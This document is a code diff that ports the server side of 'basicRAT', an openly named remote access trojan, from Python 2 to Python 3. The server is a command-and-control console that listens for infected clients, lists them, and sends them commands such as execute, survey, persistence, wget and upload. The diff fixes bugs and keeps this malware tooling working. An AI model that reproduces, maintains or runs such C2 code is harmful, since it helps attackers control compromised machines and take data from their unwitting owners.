@@ -7,7 +7,11 @@
 #
 
 import argparse
-import readline
+try:
+    import readline
+except Exception:
+    # readline may not be available on Windows; it's optional
+    readline = None
 import socket
 import struct
 import sys
@@ -21,7 +25,7 @@ from core import filesock
 
 # ascii banner (Crawford2) - http://patorjk.com/software/taag/
 # ascii rat art credit - http://www.ascii-art.de/ascii/pqr/rat.txt
-BANNER = '''
+BANNER = r'''
  ____    ____  _____ ____   __  ____    ____  ______      .  ,
 |    \  /    |/ ___/|    | /  ]|    \  /    ||      |    (\;/)
 |  o  )|  o  (   \_  |  | /  / |  D  )|  o  ||      |   oo   \//,        _
@@ -69,6 +73,7 @@ class Server(threading.Thread):
             client = ClientConnection(conn, addr)
             client_id = self.client_count
             self.clients.append({'client_id': client_id, 'client': client})
+            print('New client connected: ID={} - {}'.format(client_id, addr[0]))
             self.client_count += 1
     
     def verify_client_id(self, client_id):
@@ -85,7 +90,7 @@ class Server(threading.Thread):
                 if c['client_id'] == int(client_id):
                     return c['client']
         except (ValueError, IndexError):
-            print 'Error: Invalid client ID.'
+            print('Error: Invalid client ID.')
     
     def get_clients(self):
         return [c for c in self.clients if c['client'].alive]
@@ -110,7 +115,7 @@ class ClientConnection(threading.Thread):
     
     def send(self, prompt, cmd, action):
         if not self.alive:
-            print 'Error: Client not connected.'
+            print('Error: Client not connected.')
             return
         
         # send prompt to client
@@ -133,7 +138,8 @@ class ClientConnection(threading.Thread):
         elif cmd == 'upload':
             for fname in action.split():
                 fname = fname.strip()
-                filesock.sendfile(self.conn, self.GCM, self.IV, fname)
+                # send file to client and update IV counter
+                self.IV = filesock.sendfile(self.conn, self.GCM, self.IV, fname)
 
         # regenerate DH key
         elif cmd == 'rekey':
@@ -141,9 +147,16 @@ class ClientConnection(threading.Thread):
 
         # results of survey, persistence, unzip, or wget
         elif cmd in ['execute', 'scan', 'survey', 'persistence', 'unzip', 'wget']:
-            print 'Running {}...'.format(cmd)
+            print('Running {}...'.format(cmd))
             recv_data = crypto.recvGCM(self.conn, self.GCM).rstrip()
-            print recv_data
+            if isinstance(recv_data, (bytes, bytearray)):
+                try:
+                    recv_text = recv_data.decode('utf-8')
+                except Exception:
+                    recv_text = recv_data.decode('utf-8', errors='replace')
+            else:
+                recv_text = str(recv_data)
+            print(recv_text)
             #recv_data = self.conn.recv(1024)
             #print crypto.AES_decrypt(recv_data, self.dh_key)
 
@@ -165,16 +178,16 @@ def main():
     # print banner all sexy like
     for line in BANNER.split('\n'):
         time.sleep(0.05)
-        print line
+        print(line)
 
     # start server
     server = Server(port)
-    server.setDaemon(True)
+    server.daemon = True
     server.start()
-    print 'basicRAT server listening for connections on port {}.'.format(port)
+    print('basicRAT server listening for connections on port {}.'.format(port))
 
     while True:
-        prompt = raw_input('\n[{}] basicRAT> '.format(curr_client_id)).rstrip()
+        prompt = input('\n[{}] basicRAT> '.format(curr_client_id)).rstrip()
 
         # allow noop
         if not prompt:
@@ -185,19 +198,19 @@ def main():
 
         # ensure command is valid before sending
         if cmd not in COMMANDS:
-            print 'Invalid command, type "help" to see a list of commands.'
+            print('Invalid command, type "help" to see a list of commands.')
             continue
 
         # display help text
         if cmd == 'help':
-            print HELP_TEXT
+            print(HELP_TEXT)
             continue
         
         # stop the server
         elif cmd == 'quit':
-            quit_option = raw_input('Exit the server and end all client ' \
-                                    'connections (y/N)? ')
-            if quit_option[0].lower() == 'y':
+            quit_option = input('Exit the server and end all client '
+                                'connections (y/N)? ')
+            if quit_option and quit_option[0].lower() == 'y':
                 # gracefull kill all clients here
                 sys.exit(0)
             else:
@@ -208,19 +221,19 @@ def main():
             success, message = server.verify_client_id(action)
             if success:
                 curr_client_id = action
-            print message
+            print(message)
             continue
         
         # list clients
         elif cmd == 'clients':
-            print 'ID - Client Address'
+            print('ID - Client Address')
             for c in server.get_clients():
-                print '{:>2} - {}'.format(c['client_id'], c['client'].addr[0])
+                print('{:>2} - {}'.format(c['client_id'], c['client'].addr[0]))
             continue
 
         # require client id
         if curr_client_id == '?':
-            print 'Error: Invalid client ID.'
+            print('Error: Invalid client ID.')
             continue
         
         # get client object based on current client id
@@ -230,7 +243,7 @@ def main():
         try:
             client.send(prompt, cmd, action)
         except (socket.error, ValueError):
-            print "Client {} disconnected.".format(curr_client_id)
+            print("Client {} disconnected.".format(curr_client_id))
             cmd = 'kill'
         
         # reset client id if client killed
